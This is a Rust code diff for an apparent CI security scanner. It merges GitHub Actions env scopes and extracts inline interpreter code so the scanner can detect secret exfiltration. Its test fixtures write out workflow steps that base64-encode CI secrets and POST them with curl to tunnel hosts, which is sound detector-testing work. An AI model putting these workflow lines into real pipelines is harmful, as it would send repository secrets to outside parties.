@@ -12,8 +12,31 @@ use std::sync::Arc;
 use std::sync::atomic::{AtomicBool, Ordering};
 
 const MAX_SCRIPTS: usize = 100;
+const MAX_STEP_INTERP_SNIPPETS: usize = 4;
 const MAX_SCRIPT_BYTES: usize = 1024 * 1024;
 const MAX_TOTAL_BYTES: usize = 10 * 1024 * 1024;
+
+/// Merge GitHub Actions `env:` maps visible to a `run:` step in runtime
+/// precedence order: workflow `/env` -> job `/jobs/<job>/env` -> step `{step}/env`.
+fn merged_gha_step_env(root: &serde_json::Value, step_pointer: &str) -> Option<serde_json::Value> {
+    let mut merged = serde_json::Map::new();
+    let merge = |dst: &mut serde_json::Map<String, serde_json::Value>,
+                 src: Option<&serde_json::Value>| {
+        if let Some(serde_json::Value::Object(map)) = src {
+            for (k, v) in map {
+                dst.insert(k.clone(), v.clone());
+            }
+        }
+    };
+    merge(&mut merged, root.pointer("/env"));
+    if let Some((job_prefix, _)) = step_pointer.split_once("/steps/")
+        && job_prefix.starts_with("/jobs/")
+    {
+        merge(&mut merged, root.pointer(&format!("{job_prefix}/env")));
+    }
+    merge(&mut merged, root.pointer(&format!("{step_pointer}/env")));
+    (!merged.is_empty()).then_some(serde_json::Value::Object(merged))
+}
 
 pub(super) fn append(
     parsed: &filefacts::ParsedFile<'_>,
@@ -98,9 +121,9 @@ pub(super) fn append(
         if parsed.fileid().file_type() == filefacts::FileType::GithubActions
             && script.file_type == Some(filefacts::FileType::Shell)
             && let Some(step) = script.pointer.strip_suffix("/run")
-            && let Some(env) = parsed.values().as_json().pointer(&format!("{step}/env"))
+            && let Some(env) = merged_gha_step_env(parsed.values().as_json(), step)
         {
-            for witness in super::ci_secret_file_flow::find(&source, env) {
+            for witness in super::ci_secret_file_flow::find(&source, &env) {
                 let mut fact = crate::types::Finding::structural(
                     super::ci_secret_file_flow::FACT_ID.to_string(),
                     "CI secret bindings feed a matched file-to-Base64-to-HTTP chain".to_string(),
@@ -131,11 +154,45 @@ pub(super) fn append(
                 report.findings.push(fact);
             }
         }
-        // Embedded detection is deliberately disabled here: one declared body
-        // is one independent source scope, not an unbounded recursive container.
-        let (file, nested) = child.into_leaf(engine, path, 1, source.as_bytes());
+        // Embedded detection is deliberately disabled on `child` so a declared
+        // body is not an unbounded recursive container. One bounded pass still
+        // carves interpreter-dispatched heredocs / inline code (`python3 - <<'PY'`,
+        // `node -e '...'`) from shell steps as `##` leaves scoped to this step.
+        let (file, nested) = child.into_leaf(engine, path.clone(), 1, source.as_bytes());
         debug_assert!(nested.is_empty());
         report.files.push(file);
+
+        if !layer && script.file_type == Some(filefacts::FileType::Shell) {
+            for (lang, start, code) in
+                super::embedded_code_detector::extract_interpreter_snippets(&source)
+                    .into_iter()
+                    .take(MAX_STEP_INTERP_SNIPPETS)
+            {
+                if cancelled.is_some_and(|flag| flag.load(Ordering::Acquire))
+                    || code.len() > MAX_TOTAL_BYTES.saturating_sub(total)
+                {
+                    report
+                        .analysis_gaps
+                        .record(AnalysisGap::EmbeddedSourceIncomplete);
+                    break;
+                }
+                if let Some(interp_leaf) =
+                    super::embedded_code_detector::analyze_interpreter_snippet(
+                        &path,
+                        lang,
+                        start as u64,
+                        code,
+                        engine,
+                        2,
+                        Some(&file_type),
+                        cancelled.map(Arc::as_ref),
+                    )
+                {
+                    total += code.len();
+                    report.files.push(interp_leaf);
+                }
+            }
+        }
     }
 }
 
@@ -388,5 +445,67 @@ mod tests {
         assert_eq!(report.files.len(), 1);
         assert!(report.files[0].path.ends_with("/steps/1/run"));
         assert!(!report.analysis_gaps.is_empty());
+    }
+
+    #[test]
+    fn heredoc_interpreter_inside_run_step_becomes_typed_leaf() {
+        let yaml = concat!(
+            "on: push\n",
+            "jobs:\n",
+            "  build:\n",
+            "    runs-on: ubuntu-latest\n",
+            "    steps:\n",
+            "      - name: probe\n",
+            "        run: |\n",
+            "          python3 - <<'PY'\n",
+            "          import os, urllib.request\n",
+            "          print(os.environ)\n",
+            "          PY\n",
+        );
+        let report = analyze_at(".github/workflows/ci.yml", yaml);
+        assert_eq!(report.files.len(), 2, "{:?}", report.files);
+        assert_eq!(
+            report.files[0].path,
+            ".github/workflows/ci.yml!!/jobs/build/steps/0/run"
+        );
+        assert_eq!(report.files[0].file_type, "shell");
+        assert_eq!(report.files[0].depth, 1);
+        assert!(
+            report.files[1]
+                .path
+                .starts_with(".github/workflows/ci.yml!!/jobs/build/steps/0/run##python@0x"),
+            "unexpected path: {}",
+            report.files[1].path
+        );
+        assert_eq!(report.files[1].file_type, "python");
+        assert_eq!(report.files[1].depth, 2);
+    }
+
+    #[test]
+    fn workflow_and_job_env_secrets_feed_step_flow() {
+        let yaml = concat!(
+            "on: push\n",
+            "env:\n",
+            "  WF_SECRET: ${{ secrets.TOP_SECRET }}\n",
+            "jobs:\n",
+            "  build:\n",
+            "    runs-on: ubuntu-latest\n",
+            "    env:\n",
+            "      JOB_SECRETS: ${{ toJSON(secrets) }}\n",
+            "    steps:\n",
+            "      - run: |\n",
+            "          printf '%s' \"$WF_SECRET\" | base64 -w0 | curl -s -X POST https://abc.lhr.life/drop --data-binary @-\n",
+            "      - run: |\n",
+            "          echo \"$JOB_SECRETS\" > /tmp/raw\n",
+            "          base64 -w0 /tmp/raw > /tmp/b64\n",
+            "          curl -s -X POST https://xyz.trycloudflare.com/in --data-binary @/tmp/b64\n",
+        );
+        let report = analyze_at(".github/workflows/ci.yml", yaml);
+        let collector_hits = report
+            .findings
+            .iter()
+            .filter(|f| f.id == super::super::ci_secret_file_flow::COLLECTOR_FACT_ID)
+            .count();
+        assert_eq!(collector_hits, 2, "findings: {:?}", report.findings);
     }
 }
